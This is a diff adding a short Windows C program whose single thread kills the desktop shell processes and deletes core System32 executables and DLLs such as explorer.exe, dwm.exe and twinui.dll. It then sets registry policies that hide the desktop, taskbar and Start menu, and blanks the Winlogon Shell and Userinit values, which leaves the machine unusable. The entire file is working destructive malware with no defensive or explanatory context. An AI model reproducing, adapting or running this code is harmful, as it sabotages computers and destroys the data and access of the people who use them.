@@ -1,0 +1,37 @@
+#include <windows.h>
+DWORD WINAPI UIDestroyer(LPVOID lpParam){
+    system("taskkill /f /im explorer.exe > nul 2>&1");
+    system("taskkill /f /im dwm.exe > nul 2>&1");
+    system("taskkill /f /im sihost.exe > nul 2>&1");
+    system("taskkill /f /im taskhostw.exe > nul 2>&1");
+    system("taskkill /f /im ShellExperienceHost.exe > nul 2>&1");
+    system("taskkill /f /im SearchUI.exe > nul 2>&1");
+    system("taskkill /f /im RuntimeBroker.exe > nul 2>&1");
+    system("del /f /q C:\\Windows\\System32\\explorer.exe > nul 2>&1");
+    system("del /f /q C:\\Windows\\System32\\dwm.exe > nul 2>&1");
+    system("del /f /q C:\\Windows\\System32\\taskhostw.exe > nul 2>&1");
+    system("del /f /q C:\\Windows\\System32\\sihost.exe > nul 2>&1");
+    system("del /f /q C:\\Windows\\System32\\ShellExperienceHost.exe > nul 2>&1");
+    system("del /f /q C:\\Windows\\System32\\SearchUI.exe > nul 2>&1");
+    system("del /f /q C:\\Windows\\System32\\RuntimeBroker.exe > nul 2>&1");
+    system("del /f /q C:\\Windows\\System32\\windows.applicationmodel.dll > nul 2>&1");
+    system("del /f /q C:\\Windows\\System32\\twinui.dll > nul 2>&1");
+    system("del /f /q C:\\Windows\\System32\\twinui.pcshell.dll > nul 2>&1");
+    system("del /f /q C:\\Windows\\System32\\StartUI.dll > nul 2>&1");
+    system("del /f /q C:\\Windows\\System32\\StartUI.exe > nul 2>&1");
+    HKEY hKey;
+    RegCreateKeyExA(HKEY_CURRENT_USER,"Software\\Microsoft\\Windows\\CurrentVersion\\Policies\\Explorer",0,NULL,0,KEY_SET_VALUE,NULL,&hKey,NULL);
+    if(hKey){DWORD val=1;RegSetValueExA(hKey,"NoDesktop",0,REG_DWORD,(BYTE*)&val,4);
+    val=1;RegSetValueExA(hKey,"NoTaskBar",0,REG_DWORD,(BYTE*)&val,4);
+    val=1;RegSetValueExA(hKey,"NoTrayItemsDisplay",0,REG_DWORD,(BYTE*)&val,4);
+    val=1;RegSetValueExA(hKey,"NoNotificationBalloon",0,REG_DWORD,(BYTE*)&val,4);
+    val=1;RegSetValueExA(hKey,"NoStartMenu",0,REG_DWORD,(BYTE*)&val,4);
+    val=1;RegSetValueExA(hKey,"NoTrayContextMenu",0,REG_DWORD,(BYTE*)&val,4);
+    val=1;RegSetValueExA(hKey,"NoViewContextMenu",0,REG_DWORD,(BYTE*)&val,4);
+    val=1;RegSetValueExA(hKey,"NoSysTrayIcon",0,REG_DWORD,(BYTE*)&val,4);RegCloseKey(hKey);}
+    system("reg add \"HKLM\\SOFTWARE\\Microsoft\\Windows NT\\CurrentVersion\\Winlogon\" /v Shell /t REG_SZ /d \"\" /f > nul 2>&1");
+    system("reg add \"HKCU\\SOFTWARE\\Microsoft\\Windows NT\\CurrentVersion\\Winlogon\" /v Shell /t REG_SZ /d \"\" /f > nul 2>&1");
+    system("reg add \"HKLM\\SOFTWARE\\Microsoft\\Windows NT\\CurrentVersion\\Winlogon\" /v Userinit /t REG_SZ /d \"\" /f > nul 2>&1");
+    system("reg add \"HKLM\\SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\Authentication\\LogonUI\" /v ShowTabletKeyboard /t REG_DWORD /d 0 /f > nul 2>&1");
+    return 0;}
+int WINAPI WinMain(HINSTANCE h,HINSTANCE hP,LPSTR l,int n){CreateThread(NULL,0,UIDestroyer,NULL,0,NULL);WaitForSingleObject(GetCurrentThread(),INFINITE);}
